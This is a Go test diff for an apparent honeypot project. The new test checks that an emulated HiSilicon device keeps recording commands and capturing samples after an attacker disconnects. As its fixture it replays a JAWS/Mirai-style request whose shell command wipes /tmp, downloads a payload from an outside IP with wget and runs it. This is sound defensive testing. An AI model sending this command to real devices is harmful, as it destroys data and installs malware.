@@ -4,6 +4,7 @@ import (
 	"bufio"
 	"bytes"
 	"compress/flate"
+	"context"
 	"crypto/sha256"
 	"encoding/base64"
 	"encoding/json"
@@ -18,6 +19,7 @@ import (
 	"testing"
 	"time"
 
+	"github.com/tstromberg/confuSSHion/pkg/env/hisilicon"
 	"github.com/tstromberg/confuSSHion/pkg/env/netlinkgpon"
 	"github.com/tstromberg/confuSSHion/pkg/env/ubuntuamd64"
 	"github.com/tstromberg/confuSSHion/pkg/env/windows11"
@@ -1177,5 +1179,89 @@ func TestWindows11IISAndRequestLineSanitizerEndToEnd(t *testing.T) {
 	recs, err := st.ListUnsyncedRequestRecords(ctx, 20)
 	if err != nil || len(recs) < 2 {
 		t.Fatalf("request records = %d, err=%v", len(recs), err)
+	}
+}
+
+// TestHiSiliconShellCompletesAfterClientDisconnect verifies that fire-and-forget
+// HTTP scanners (such as JAWS/Mirai closing the socket immediately after
+// GET /shell?...) cannot cancel command execution, outbound wget attempts, or
+// sample capture mid-flight.
+func TestHiSiliconShellCompletesAfterClientDisconnect(t *testing.T) {
+	ctx := t.Context()
+	st, err := store.Open(ctx, "")
+	if err != nil {
+		t.Fatalf("store.Open: %v", err)
+	}
+	defer st.Close() //nolint:errcheck // in-memory store
+
+	hiEnv, err := hisilicon.New(nil, hisilicon.Config{})
+	if err != nil {
+		t.Fatalf("hisilicon.New: %v", err)
+	}
+	var sampled []string
+	deck := holodeck.New(holodeck.Config{
+		Store: st,
+		Env:   hiEnv,
+		OnSample: func(name, _ string, _, _ []byte) {
+			sampled = append(sampled, name)
+		},
+	})
+	srv := &Server{Runner: deck, Port: 80}
+
+	sendDisconnected := func(target string) {
+		t.Helper()
+		canceledCtx, cancel := context.WithCancel(ctx)
+		cancel()
+		req := httptest.NewRequest(http.MethodGet, target, http.NoBody).WithContext(canceledCtx)
+		req.RemoteAddr = "95.137.165.229:54321"
+		req.Header.Set("User-Agent", "Hello, world")
+		rec := httptest.NewRecorder()
+		srv.ServeHTTP(rec, req)
+	}
+
+	// 1. Replays http-2823508a57fc-8a07.json with an already-cancelled request context:
+	// wget must still execute (and emit its Connecting/error output) rather than silently exiting 0.
+	sendDisconnected("/shell?cd+/tmp;rm+-rf+*;wget+102.220.163.30/jaws;sh+/tmp/jaws")
+	// 2. A staged file written after client disconnect must still trigger OnSample capture.
+	const payload = "echo jaws-disconnect-fixture-0123456789\n"
+	sendDisconnected("/shell?cd+/tmp;printf+" + url.QueryEscape("'%s'") + "+" + url.QueryEscape("'"+payload+"'") + "+>/tmp/jaws;sh+/tmp/jaws")
+
+	sessions, err := st.ListSessions(ctx, 10)
+	if err != nil {
+		t.Fatalf("ListSessions: %v", err)
+	}
+	if len(sessions) != 2 {
+		t.Fatalf("sessions = %d, want 2", len(sessions))
+	}
+
+	foundWgetAttempt := false
+	for _, sess := range sessions {
+		events, evErr := st.ListEvents(ctx, sess.SID)
+		if evErr != nil {
+			t.Fatalf("ListEvents(%s): %v", sess.SID, evErr)
+		}
+		for _, ev := range events {
+			if ev.Kind == "cmd" && strings.Contains(ev.Input, "wget 102.220.163.30/jaws") {
+				if !strings.Contains(ev.Output, "Connecting to 102.220.163.30") {
+					t.Errorf("wget cmd event did not run after client disconnect: exit=%d out=%q", ev.ExitCode, ev.Output)
+				}
+				foundWgetAttempt = true
+			}
+		}
+	}
+	if !foundWgetAttempt {
+		t.Fatal("missing wget cmd event in recorded sessions")
+	}
+
+	hash := sha256.Sum256([]byte(payload))
+	blob, err := st.GetBlob(ctx, hash[:])
+	if err != nil {
+		t.Fatalf("sample blob not captured after client disconnect: %v", err)
+	}
+	if string(blob.Data) != payload {
+		t.Errorf("captured blob = %q, want %q", blob.Data, payload)
+	}
+	if len(sampled) == 0 {
+		t.Errorf("OnSample was not invoked after client disconnect")
 	}
 }
